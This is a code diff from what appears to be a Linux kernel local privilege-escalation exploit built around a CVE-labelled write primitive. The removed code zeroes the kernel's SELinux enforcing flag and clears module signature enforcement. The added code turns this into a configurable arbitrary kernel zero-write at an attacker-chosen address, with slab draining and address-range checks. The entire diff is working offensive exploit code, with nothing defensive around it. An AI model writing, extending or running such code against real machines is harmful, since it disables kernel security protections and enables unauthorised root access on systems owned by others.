@@ -8,104 +8,9 @@
 #include "support/decls.hpp"
 #include "support/fatal_error.hpp"
 
-#include <cstring>
 #include <unistd.h>
 
 namespace lsprivilege::session::backend {
-    namespace {
-        bool verify_selinux_permissive() {
-            if (!attack::check_selinux_off()) return false;
-            pr_success("SELinux permissive\n");
-            return true;
-        }
-
-        StageResult w1_only(ExploitSession &session) {
-            if (attack::check_selinux_off()) {
-                pr_success("SELinux already permissive\n");
-                return StageResult::Done;
-            }
-            if (!attack::enforce_readable()) {
-                pr_warning("SELinux enforce unreadable; assuming enforcing and running W1\n");
-            }
-            attack::timer_mark("pre-W1 drain");
-            const uintptr_t target =
-                    session.addresses.data_alias(lsprivilege::profile::selinux_enforcing());
-            if (!attack::in_direct_map(target)) {
-                pr_warning("W1: SELinux: target 0x%016zx is outside the kernel address bound, not attempting\n",
-                           target);
-                pr_warning("Write 1 failed\n");
-                return StageResult::Failed;
-            }
-            attack::slab_drain();
-            pr_info("W1: SELinux attempt 1/1\n");
-            const memory::WriteRequest request =
-                    memory::WriteRequest::make(target, memory::WriteMode::Zero, false);
-            const Status routed = Cve2026_43499Policy::attack_write(
-                    session, request, "W1: SELinux");
-            if (!routed) {
-                pr_warning("W1: SELinux attempt 1 route failed; backing off\n");
-                usleep(100000);
-            } else {
-                const uint32_t settle_us = session.profile.w1_settle_us();
-                if (settle_us) usleep(settle_us);
-                if (verify_selinux_permissive()) {
-                    pr_success("W1 done (w1-only); exiting\n");
-                    support::log_sync();
-                    return StageResult::Done;
-                }
-                usleep(50000);
-            }
-            if (verify_selinux_permissive()) {
-                pr_success("W1 done (w1-only); exiting\n");
-                support::log_sync();
-                return StageResult::Done;
-            }
-            pr_warning("Write 1 failed\n");
-            return StageResult::Failed;
-        }
-
-        bool sig_enforce_is_clear(bool *readable) {
-            char buf[32] = {};
-            support::read_first_line("/sys/module/module/parameters/sig_enforce",
-                                     buf, sizeof(buf));
-            if (readable) *readable = std::strcmp(buf, "unreadable") != 0;
-            pr_info("sig_enforce=%s\n", buf);
-            return buf[0] == 'N' || buf[0] == '0';
-        }
-
-        StageResult zero_only(ExploitSession &session, uint64_t image_addr) {
-            if (!attack::check_selinux_off()) {
-                pr_warning("SELinux not Permissive; refusing zero-only write\n");
-                return StageResult::Failed;
-            }
-            const uintptr_t target =
-                    session.addresses.data_alias(static_cast<uintptr_t>(image_addr));
-            pr_info("W1c: target image=0x%016llx alias=0x%016zx\n",
-                    static_cast<unsigned long long>(image_addr), target);
-            if (!attack::in_direct_map(target)) {
-                pr_warning("W1c: target is outside the kernel address bound, not attempting\n");
-                return StageResult::Failed;
-            }
-            const memory::WriteRequest request =
-                    memory::WriteRequest::make(target, memory::WriteMode::Zero, true);
-            const Status ok = Cve2026_43499Policy::attack_write(
-                    session, request, "W1c: extra zero write");
-            if (!ok) {
-                pr_warning("W1c: extra zero write did not verify\n");
-                return StageResult::Failed;
-            }
-            bool readable = false;
-            const bool cleared = sig_enforce_is_clear(&readable);
-            if (readable && !cleared) {
-                pr_warning("sig_enforce still enforcing after zero-only write\n");
-                return StageResult::Failed;
-            }
-            pr_success("zero-only done\n");
-            support::log_sync();
-            return StageResult::Done;
-        }
-    } // namespace
-
     StageResult Cve2026_43499Policy::run_setup(ExploitSession &session,
                                                const profile::kernel_offsets &decoded) {
         session.heap.init();
@@ -131,9 +36,8 @@ namespace lsprivilege::session::backend {
     }
 
     Status Cve2026_43499Policy::attack_write(ExploitSession &session,
-                                              const memory::WriteRequest &request,
-                                              const char *desc) {
-        pr_info("=== %s === target=0x%016zx mode=%d leaf=%d\n", desc,
+                                              const memory::WriteRequest &request) {
+        pr_info("=== kernel write === target=0x%016zx mode=%d leaf=%d\n",
                 request.target, static_cast<int32_t>(request.mode),
                 !request.preserve_child);
         if (!attack::in_direct_map(request.target)) {
@@ -155,19 +59,41 @@ namespace lsprivilege::session::backend {
         return routed;
     }
 
-    StageResult Cve2026_43499Policy::run_recover(ExploitSession &session,
-                                                 const profile::kernel_offsets &decoded) {
+    StageResult Cve2026_43499Policy::run_write(ExploitSession &session,
+                                               const profile::kernel_offsets &decoded) {
+        const config::WriteSpec spec = config::runtime_config_snapshot().write;
+        if (!spec.enabled || spec.image_addr == 0) {
+            pr_error("missing kernel write target\n");
+            return StageResult::Failed;
+        }
         if (run_setup(session, decoded) != StageResult::Continue) {
             return StageResult::Failed;
         }
-        const config::RuntimeConfig &runtime = config::runtime_config_snapshot();
-        if (runtime.run_mode == config::RunMode::W1Only) {
-            return w1_only(session);
+
+        const uintptr_t target =
+                session.addresses.data_alias(static_cast<uintptr_t>(spec.image_addr));
+        pr_info("write target image=0x%016llx alias=0x%016zx leaf=%d\n",
+                static_cast<unsigned long long>(spec.image_addr), target,
+                spec.leaf ? 1 : 0);
+        if (!attack::in_direct_map(target)) {
+            pr_warning("target is outside the kernel address bound, not attempting\n");
+            return StageResult::Failed;
         }
-        if (runtime.run_mode == config::RunMode::ZeroOnly) {
-            return zero_only(session, runtime.zero_write.image_addr);
+
+        attack::timer_mark("pre-write drain");
+        attack::slab_drain();
+        const memory::WriteRequest request =
+                memory::WriteRequest::make(target, memory::WriteMode::Zero, spec.leaf);
+        const Status ok = attack_write(session, request);
+        if (!ok) {
+            pr_warning("kernel write route did not verify\n");
+            support::log_sync();
+            return StageResult::Failed;
         }
-        pr_warning("no mode selected (use --w1-only or --zero-only)\n");
-        return StageResult::Failed;
+        const uint32_t settle_us = session.profile.w1_settle_us();
+        if (settle_us) usleep(settle_us);
+        pr_success("kernel write done\n");
+        support::log_sync();
+        return StageResult::Done;
     }
 } // namespace lsprivilege::session::backend
